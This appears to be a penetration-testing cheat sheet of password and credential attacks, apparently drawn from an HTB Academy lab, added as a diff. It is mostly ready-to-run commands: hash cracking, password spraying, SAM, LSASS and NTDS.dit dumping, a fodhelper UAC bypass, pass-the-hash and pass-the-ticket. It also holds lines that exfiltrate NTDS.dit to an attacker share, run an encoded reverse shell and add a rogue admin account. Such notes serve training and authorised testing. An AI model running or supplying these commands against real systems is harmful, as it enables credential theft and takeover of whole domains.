@@ -1,0 +1,401 @@
+==================================================================
+PASSWORD ATTACKS CHEAT SHEET
+Format: command(s) first, then a "#" line explaining what it does.
+Replace IP / USER / PASS / DOMAIN / PATH placeholders with real values.
+==================================================================
+
+
+##################################################################
+# 1. HASH IDENTIFICATION & CRACKING BASICS
+##################################################################
+
+hashid -j '<hash>'
+# Identifies the likely hash type(s) a given hash string could be.
+
+hashcat -a 0 -m 0 e3e3ec5831ad5e7288241960e5d4fdb8 /usr/share/wordlists/rockyou.txt
+# Cracks an MD5 hash using a wordlist (dictionary) attack with rockyou.txt.
+
+john --format=RIPEMD-128 --wordlist=/usr/share/wordlists/rockyou.txt passwd
+# Cracks a RIPEMD-128 hash from the passwd file using the rockyou wordlist.
+
+john --single passwd
+# Single-crack mode: generates guesses from the username/GECOS info in the file itself.
+
+hashcat -a 3 -m 0 '1e293d6912d074c0fd15844d803400dd' '?u?l?l?l?l?d?s'
+# Mask attack: tries every combination matching Upper-lower-lower-lower-lower-digit-symbol.
+
+cewl DOMAIN -d 4 -m 6 --lowercase -w inlane.wordlist
+# Crawls DOMAIN (depth 4) and builds a lowercase wordlist from words >= 6 chars.
+
+hashcat matk.txt -r custom.rule --stdout | sort -u > candidates.txt
+# Applies custom.rule to matk.txt and saves unique mutated candidates to a file.
+
+office2john Confidential.xlsx > test.hash
+# Extracts the password hash from an Office file into a John-crackable format.
+# (same pattern for other *2john tools: zip2john, rar2john, ssh2john, pdf2john...)
+
+
+##################################################################
+# 2. ENCRYPTED FILES & DISKS
+##################################################################
+
+for i in $(cat rockyou.txt);do openssl enc -aes-256-cbc -d -in GZIP.gzip -k $i 2>/dev/null| tar xz;done
+# Tries every password in rockyou.txt against an AES-256-CBC archive; extracts on success.
+
+bitlocker2john -i Backup.vhd > backup.hashes
+# Extracts BitLocker hash/recovery info from a VHD image.
+
+grep "bitlocker\$0" backup.hashes > backup.hash
+# Isolates the relevant BitLocker hash entry from the output.
+
+hashcat -a 0 -m 22100 'CATFILE' /usr/share/wordlists/rockyou.txt
+# Cracks the extracted BitLocker hash with a dictionary attack.
+
+sudo losetup -f -P Backup.vhd
+# Attaches the VHD to a free loop device and detects its partitions.
+
+sudo dislocker /dev/loop0p2 -uPASSWORD -- /media/bitlocker
+# Unlocks the BitLocker partition with a known password, exposing the decrypted volume.
+
+sudo mount -o loop /media/bitlocker/dislocker-file /media/bitlockermount
+# Mounts the decrypted BitLocker volume so its files are browsable.
+
+
+##################################################################
+# 3. NETWORK SERVICE ATTACKS (BRUTE FORCE / SPRAY / STUFFING)
+##################################################################
+
+hydra -L user.list -P password.list PROTOCOL://IP
+# Username/password dictionary (brute-force) attack against a network service.
+
+hydra -C user_pass.list ssh://IP
+# Credential stuffing: tries known user:pass PAIRS (from a breach) instead of a full matrix.
+
+netexec PROTOCOL IP -u USER -p PASS
+# Connects to a target service with NetExec using the given credentials.
+
+netexec smb <CIDR> -u users.list -p 'DefaultPass123!'
+# Password spraying: one likely password tried against MANY users/hosts at once
+# (avoids lockouts caused by hammering a single account with many guesses).
+
+ssh-keygen -yf /the-file
+# Extracts the public key from an existing SSH private key (useful for key ID/verification).
+
+
+##################################################################
+# 4. USERNAME ENUMERATION
+##################################################################
+
+ruby username-anarchy -i /home/ltnbob/names.txt
+# Generates likely username variations (jsmith, j.smith, smithj...) from real names.
+
+./kerbrute_linux_amd64 userenum --dc 10.129.201.57 --domain inlanefreight.local names.txt
+# Enumerates VALID domain usernames against a DC via Kerberos pre-auth responses.
+
+
+##################################################################
+# 5. WINDOWS LOCAL CREDENTIAL DUMPING (SAM / SYSTEM / SECURITY)
+##################################################################
+
+reg.exe save hklm\SAM C:\sam.save
+# Saves the SAM registry hive to disk for offline extraction.
+# (repeat the same reg.exe save pattern for SYSTEM and SECURITY hives)
+
+python3 /usr/share/doc/python3-impacket/examples/secretsdump.py -sam sam.save -security security.save -system system.save LOCAL
+# Extracts local account hashes and secrets from the saved registry hives, offline.
+
+sudo hashcat -m 1000 hashestocrack.txt /usr/share/wordlists/rockyou.txt
+# Cracks NTLM hashes with a wordlist attack.
+
+hashcat -m 2100 '$DCC2$10240#administrator#23d97555681813db79b2ade4b4a6ff25' /usr/share/wordlists/rockyou.txt
+# Cracks a cached domain credential (DCC2 / MSCash2) with a wordlist attack.
+
+netexec smb TARGET_IP -u Bob -p 'HTB_@cademy_stdnt!' --sam
+netexec smb TARGET_IP -u Bob -p 'HTB_@cademy_stdnt!' --lsa
+# Remotely dumps SAM account hashes, or LSA secrets, over SMB -- no local reg.exe needed.
+
+
+##################################################################
+# 6. LSASS & CREDENTIAL MANAGER
+##################################################################
+
+tasklist /svc
+# Lists running processes -- used here to find the LSASS PID.
+
+rundll32 C:\windows\system32\comsvcs.dll, MiniDump PID C:\lsass.dmp full
+# Dumps LSASS process memory to a file using a built-in, signed Windows DLL (LOLBin).
+
+pypykatz lsa minidump /home/peter/Documents/lsass.dmp
+# Parses an LSASS minidump offline and extracts authentication material from it.
+
+############################ Credential Manager #########################
+
+rundll32 keymgr.dll,KRShowKeyMgr
+# Opens the Windows Stored User Names and Passwords (Credential Manager) UI.
+
+cmdkey /list
+# Lists credentials currently stored for the current Windows user.
+
+runas /savecred /user:SRV01\mcharles cmd
+# Opens a command prompt using a PREVIOUSLY SAVED credential for mcharles (no password prompt).
+
+mimikatz # privilege::debug
+mimikatz # sekurlsa::credman
+# Elevates to debug privilege, then dumps secrets held by Credential Manager.
+
+mimikatz # dpapi::chrome /in:"C:\Users\bob\AppData\Local\Google\Chrome\User Data\Default\Login Data" /unprotect
+# Decrypts DPAPI-protected Chrome saved logins.
+
+
+##################################################################
+# 7. UAC BYPASS (FODHELPER)
+##################################################################
+
+reg add "HKCU\Software\Classes\ms-settings\shell\open\command" /d "cmd.exe" /f
+# Points the ms-settings auto-elevate handler at cmd.exe.
+
+reg add "HKCU\Software\Classes\ms-settings\shell\open\command" /v "DelegateExecute" /f
+# Adds the empty DelegateExecute value required to trigger the bypass.
+
+fodhelper.exe
+# Launches the auto-elevated fodhelper component, which runs the configured command
+# as high-integrity WITHOUT a UAC prompt.
+
+
+##################################################################
+# 8. DOMAIN-WIDE DUMPING -- NTDS.dit
+##################################################################
+
+./username-anarchy -i /home/ltnbob/names.txt
+# create list of AD usernames on the domain 
+
+./kerbrute_linux_amd64 userenum --dc 10.129.201.57 --domain inlanefreight.local names.txt
+# username enumeration
+
+vssadmin CREATE SHADOW /For=C:
+# Creates a Volume Shadow Copy of C:, which bypasses the file lock on NTDS.dit.
+
+cmd.exe /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\Windows\NTDS\NTDS.dit c:\NTDS\NTDS.dit
+
+PS C:\NTDS> cmd.exe /c move C:\NTDS\NTDS.dit \\10.10.15.30\CompData
+# Copies NTDS.dit out of the shadow copy, then exfils it to an attacker-controlled share.
+
+impacket-secretsdump -ntds NTDS.dit -system SYSTEM LOCAL
+# Extracts every domain account's hashes from NTDS.dit using the SYSTEM hive, offline.
+
+netexec smb 10.129.201.57 -u bwilliamson -p P@55w0rd! -M ntdsutil
+# One-shot: triggers the shadow-copy + NTDS.dit extraction remotely over SMB.
+
+
+##################################################################
+# 9. CREDENTIAL HUNTING TOOLS
+##################################################################
+
+start LaZagne.exe all
+# Searches a Windows system for passwords saved by dozens of common applications.
+
+findstr /SIM /C:"password" *.txt *.ini *.cfg *.config *.xml *.git *.ps1 *.yml
+# Greps Windows files for the literal string "password" across common config extensions.
+
+sudo python3 mimipenguin.py
+# Extracts plaintext-recoverable credentials from Linux process memory.
+
+python3.9 firefox_decrypt.py
+# Decrypts and dumps saved logins from a local Firefox profile.
+
+python3 laZagne.py all
+# LaZagne's Linux/cross-platform module -- searches installed apps for saved passwords.
+
+./Pcredz -f demo.pcapng -t -v
+# Extracts credentials (and other juicy data) directly out of a packet capture file.
+
+Snaffler.exe -s
+# Crawls accessible network shares hunting for files likely to contain secrets.
+
+nxc smb 10.129.234.121 -u mendres -p 'Inlanefreight2025!' --spider IT --content --pattern "passw"
+# Spiders the IT share over SMB, searching file CONTENTS for a given keyword pattern.
+
+
+##################################################################
+# 10. LINUX LOCAL CREDENTIAL FILES
+##################################################################
+
+sudo cp /etc/passwd /tmp/passwd.bak
+sudo cp /etc/shadow /tmp/shadow.bak
+unshadow /tmp/passwd.bak /tmp/shadow.bak > /tmp/unshadowed.hashes
+# Merges passwd + shadow into one crackable file (hashcat/John need both together).
+
+cat /etc/security/opasswd
+# Shows PAST password hashes -- useful to confirm a user's habitual pattern/reuse.
+
+hashcat -m 1800 -a 0 /tmp/unshadowed.hashes rockyou.txt -o /tmp/unshadowed.cracked
+# Cracks the merged passwd+shadow file with a dictionary attack.
+
+for l in $(echo ".conf .config .cnf");do echo -e "\nFile extension: " $l; find / -name *$l 2>/dev/null | grep -v "lib\|fonts\|share\|core" ;done
+# Hunts across the filesystem for config files that might hold credentials.
+
+find /home/* -type f -name "*.txt" -o ! -name "*.*"
+# Searches home directories for text files or extension-less files (notes, dumps, etc).
+
+
+##################################################################
+# 11. PASS-THE-HASH (PtH)
+##################################################################
+
+mimikatz # privilege::debug
+mimikatz # sekurlsa::pth /user:julio /rc4:64F12CDDAA88057E06A81B54E73B949B /domain:inlanefreight.htb /run:cmd.exe
+# Opens a new cmd.exe running as julio using only his NTLM hash -- no plaintext needed.
+
+Import-Module .\Invoke-TheHash.psd1
+Invoke-SMBExec -Target 172.16.1.10 -Domain inlanefreight.htb -Username julio -Hash 64F12CDDAA88057E06A81B54E73B949B -Command "net user mark Password123 /add && net localgroup administrators mark /add" -Verbose
+# PtH over SMB: creates a new local admin user on the target using only the NTLM hash.
+
+Invoke-WMIExec -Target DC01 -Domain inlanefreight.htb -Username julio -Hash 64F12CDDAA88057E06A81B54E73B949B -Command "powershell -e <base64_revshell>"
+# PtH over WMI: executes an encoded reverse-shell command on the target.
+
+impacket-psexec administrator@10.129.201.126 -hashes :30B3783CE2ABF1AF70F77D0660CF3453
+# PtH from Linux via Impacket's psexec implementation (just the NT hash after the colon).
+
+netexec smb 172.16.1.0/24 -u Administrator -d . -H 30B3783CE2ABF1AF70F77D0660CF3453 -x COMMAND
+# PtH across an entire subnet in one command, running COMMAND on every host that accepts it.
+
+evil-winrm -i 10.129.201.126 -u Administrator -H 30B3783CE2ABF1AF70F77D0660CF3453
+# Opens a WinRM shell authenticating with the NTLM hash instead of a password.
+
+reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f
+# Enables Restricted Admin Mode, which allows RDP logon via hash instead of password.
+
+xfreerdp /v:10.129.201.126 /u:julio /pth:64F12CDDAA88057E06A81B54E73B949B
+# Connects over RDP using Pass-the-Hash (requires Restricted Admin Mode enabled above).
+
+
+##################################################################
+# 12. KERBEROS -- OVERPASS-THE-HASH & PASS-THE-TICKET
+##################################################################
+
+mimikatz # sekurlsa::pth /user:julio /rc4:64f12cddaa88057e06a81b54e73b949b /domain:inlanefreight.htb /run:cmd.exe
+# Spawns a new session as julio using his RC4(NTLM) key -- this is also the Kerberos path.
+
+mimikatz # sekurlsa::pth /domain:inlanefreight.htb /user:plaintext /ntlm:3f74aa8f08f712f09cd5177b5c1ce50f
+# Pass-the-Key: opens a cmd.exe for that user using only their NTLM key material.
+
+mimikatz # privilege::debug
+mimikatz # sekurlsa::tickets /export
+# Exports ALL Kerberos tickets currently cached in memory (every ticket if run as admin).
+
+Rubeus.exe dump /nowrap
+# Dumps cached Kerberos tickets in base64 form (no line-wrapping, easy to copy/paste).
+
+mimikatz # privilege::debug
+mimikatz # sekurlsa::ekeys
+# Dumps Kerberos key material (NTLM/AES keys) for logged-on users -- feeds overpass-the-hash.
+
+kerberos::ptt ticket.kirbi
+Rubeus.exe ptt /ticket:ticket.kirbi
+# Pass-the-Ticket: injects an existing .kirbi ticket into the current logon session.
+
+Rubeus.exe asktgt /domain:inlanefreight.htb /user:plaintext /aes256:<AES_KEY> /nowrap
+# Overpass-the-hash: mints a brand-new TGT for a user from their AES key, no admin rights needed.
+
+Rubeus.exe asktgt /domain:inlanefreight.htb /user:plaintext /rc4:3f74aa8f08f712f09cd5177b5c1ce50f /ptt
+# Same idea using the RC4/NTLM key, and /ptt injects the new TGT immediately.
+
+Rubeus.exe ptt /ticket:[0;6c680]-2-0-40e10000-plaintext@krbtgt-inlanefreight.htb.kirbi
+# Passes a specific saved .kirbi ticket file into the current session.
+
+PS C:\tools> [Convert]::ToBase64String([IO.File]::ReadAllBytes("ticket.kirbi"))
+Rubeus.exe ptt /ticket:<pasted_base64_ticket>
+# Converts a .kirbi to base64 (for exfil/paste) and shows injecting straight from base64.
+
+mimikatz # kerberos::ptt "C:\Users\plaintext\Desktop\Mimikatz\ticket.kirbi"
+# Same Pass-the-Ticket operation, done via Mimikatz instead of Rubeus.
+
+kerberos::ptt "C:\Users\Administrator.WIN01\Desktop\john.kirbi"
+exit
+powershell
+Enter-PSSession -ComputerName DC01
+# Injects john's ticket into the current cmd session, then opens a PS remoting session
+# that inherits that ticket's Kerberos identity.
+
+Rubeus.exe createnetonly /program:"C:\Windows\System32\cmd.exe" /show
+Rubeus.exe asktgt /user:john /domain:inlanefreight.htb /aes256:<AES_KEY> /ptt
+Enter-PSSession -ComputerName DC01
+# Creates an isolated 'sacrificial' logon session first, THEN injects a minted ticket into
+# it -- keeps your real/original session identity untouched.
+
+
+##################################################################
+# 13. KERBEROS FROM LINUX -- KEYTABS & CCACHE
+##################################################################
+
+realm list
+# Shows what AD domain (if any) this Linux host is joined to.
+
+find / -name *keytab* -ls 2>/dev/null
+# Hunts the filesystem for keytab files (long-term keys for a service/user account).
+
+env | grep -i krb5
+# Finds the KRB5CCNAME path -- where the current cached ticket is stored.
+
+klist
+# Lists Kerberos tickets currently held by the active session.
+
+klist -k -t /opt/specialfiles/carlos.keytab
+# Reads a keytab file, listing its principal(s) and encryption types.
+
+kinit carlos@INLANEFREIGHT.HTB -k -t /opt/specialfiles/carlos.keytab
+# Requests a fresh TGT for carlos using the keytab's key material -- no password needed.
+
+python3 /opt/keytabextract.py /opt/specialfiles/carlos.keytab
+# Extracts the NTLM hash / secret key directly out of a keytab file.
+
+cp /tmp/krb5cc_647401106_I8I133 .
+export KRB5CCNAME=/root/krb5cc_647401106_I8I133
+# Points the shell's Kerberos context at a cached ticket found elsewhere on disk --
+# effectively 'becomes' that ticket's owner for any Kerberos auth.
+
+impacket-ticketConverter krb5cc_647401106_I8I133 julio.kirbi
+# Converts between Linux ccache format and Windows .kirbi format (works both directions).
+
+smbclient //dc01/C$ -k -c ls -no-pass
+# -k uses the active Kerberos ticket for auth instead of a password.
+
+./linikatz.sh 
+# its like mimikatz we use to get valid tickets on linux ( like ccache ) 
+
+
+##################################################################
+# QUICK PICKER -- "I have X, I need Y"
+##################################################################
+
+Have a hash + a plausible wordlist
+  -> hashcat -a 0 -m <mode> hash wordlist   (add -r rule.file to mutate)
+
+Know the exact password shape (e.g. Capital+4 letters+2 digits)
+  -> hashcat -a 3 -m <mode> hash '?u?l?l?l?l?d?d'
+
+A file/archive/disk is the actual barrier
+  -> <tool>2john file > hash   OR brute the decrypt call directly (openssl / dislocker)
+
+Local admin on one Windows box
+  -> dump SAM+SYSTEM+SECURITY, then crack offline or pivot to LSASS/Credential Manager
+
+Domain Admin / Enterprise Admin rights
+  -> grab NTDS.dit via shadow copy -- compromises every domain account at once
+
+A hash won't crack in reasonable time
+  -> Pass-the-Hash (NTLM) or Overpass-the-Hash / Pass-the-Ticket (Kerberos)
+
+NTLM is disabled/restricted but Kerberos still works
+  -> Overpass-the-hash or Pass-the-Ticket via Rubeus or Mimikatz
+
+No hash yet, only usernames
+  -> password spraying (netexec) or credential stuffing (hydra -C) from a breach list
+
+Have a plaintext password          -> normal logon
+Have an NTLM/AES KEY only          -> overpass-the-hash (mint a new TGT)
+Have an actual TICKET (.kirbi/ccache) -> Pass-the-Ticket (reuse it directly)
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
